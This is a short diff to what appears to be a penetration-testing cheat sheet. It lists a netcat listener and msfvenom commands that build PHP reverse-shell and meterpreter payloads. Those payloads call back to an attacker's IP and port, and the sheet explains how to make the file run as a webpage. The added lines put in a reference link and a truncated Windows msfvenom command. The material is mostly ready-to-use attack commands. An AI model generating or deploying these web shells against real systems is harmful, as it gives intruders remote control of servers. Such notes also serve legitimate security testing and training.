@@ -2,6 +2,8 @@
 * nc -nlvp 4444
 
 ## Create web payloads
+* Ref: https://www.offensive-security.com/metasploit-unleashed/msfvenom/
+* msfvenom -a x86 --platform Windows ...
 * PHP: msfvenom -p php/reverse_php LHOST=<Your IP Address> LPORT=<Your Port to Connect On> -f raw > shell.php
 * PHP 2: msfvenom -p php/meterpreter_reverse_tcp LHOST=<Your IP Address> LPORT=<Your Port to Connect On> -f raw > shell.php
 > * Then we need to add the <?php at the first line of the file so that it will execute as a PHP webpage:
